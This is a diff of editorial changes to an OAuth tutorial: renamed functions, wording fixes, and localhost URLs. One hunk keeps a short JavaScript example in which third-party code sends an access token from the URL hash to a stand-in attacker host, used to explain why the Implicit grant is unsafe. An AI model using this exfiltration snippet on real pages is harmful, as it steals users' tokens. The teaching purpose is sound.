@@ -366,7 +366,7 @@ Here's the `refresh` server side route, which accesses the refresh token and tri
 
 <ExtractedCode src="example-modern-guide-to-oauth/index.snippet.refreshRoute.mjs" lang="javascript" />
 
-Here's the `refreshJWT` code which actually performs the token refresh:
+Here's the `refreshJWTs` code which actually performs the token refresh:
 
 <ExtractedCode src="example-modern-guide-to-oauth/common.snippet.refreshJWTs.mjs" lang="javascript" />
 
@@ -404,7 +404,7 @@ First, let's update the `handleTokens` function to store the tokens in the datab
 
 <ExtractedCode src="example-modern-guide-to-oauth/snippets.snippet.handleTokensDatabase.js" lang="javascript" />
 
-Now the tokens are safely stored in our database, we can retrieve them in our ToDo completion API endpoint and send the WUPHF. Here is some pseudo-code that implements this feature:
+Now the tokens are safely stored in our database, we can retrieve them in our ToDo completion API endpoint and send the WUPHF. Here is an example that implements this feature:
 
 <ExtractedCode src="example-modern-guide-to-oauth/snippets.snippet.sendWuphf.js" lang="javascript" />
 
@@ -459,12 +459,12 @@ Let's assume that our code is 100% secure and we don't have to worry about it. T
 If a third-party library wanted to steal an access token from our dummy application, all it would need to do is run this code:
 
 ```javascript
-if (window.location.hash.contains('access_token')) {
+if (window.location.hash.includes('access_token')) {
   fetch('http://steal-those-tokens.com/yummy?hash=' + window.location.hash);
 }
 ```
 
-Three lines of code and the access token has been stolen. The application at `http://steal-those-tokens.com/yummy` can save these off, call the `login.twgtl.com` to verify the tokens are useful, and then can call APIs and other resources presenting the `access_token`. Oops.
+Three lines of code and the access token has been stolen. The application at `http://steal-those-tokens.com/yummy` can save these off, call `http://localhost:9011` to verify the tokens are useful, and then can call APIs and other resources presenting the `access_token`. Oops.
 
 As you can see, the risk of leaking tokens is far too high to ever consider using the Implicit grant. This is why we recommend that no one ever use this grant.
 
@@ -509,7 +509,7 @@ The Client Credentials grant leverages the Token endpoint of the OAuth server an
 
 You can send the `client_id` and `client_secret` in the request body or you can send them in using Basic access authorization in the `Authorization` header. We'll send them in the body below to keep things consistent with the code from the Authorization Code grant above.
 
-Let's rework our TWGTL application to use the Client Credentials grant in order to support two different backends making APIs calls to each other. If you recall from above, our code that completed a TWGTL ToDo item also sent out a WUPHF. This was all inline but could have been separated out into different backends or microservices. I hear microservices are hot right now.
+Let's rework our TWGTL application to use the Client Credentials grant in order to support two different backends making API calls to each other. If you recall from above, our code that completed a TWGTL ToDo item also sent out a WUPHF. This was all inline but could have been separated out into different backends or microservices. I hear microservices are hot right now.
 
 Let's update our code to move the WUPHF call into a separate service:
 
@@ -574,7 +574,7 @@ router.post('/send', async (req, res, next) => {
 
 We've now separated the code that is responsible for completing ToDos from the code that sends the WUPHF. The only thing left to do is hook this code up to our OAuth server in order to generate access tokens and verify them.
 
-Because this is machine to machine communication, the user's access tokens are irrelevant. We don't care if the user has permissions to call the WUPHF microservice. Instead, the Todo API will authenticate against `login.twgtl.com` and receive an access token for its own use.
+Because this is machine to machine communication, the user's access tokens are irrelevant. We don't care if the user has permissions to call the WUPHF microservice. Instead, the Todo API will authenticate against `http://localhost:9011` and receive an access token for its own use.
 
 Here's the code that generates the access token using the Client Credentials grant:
 
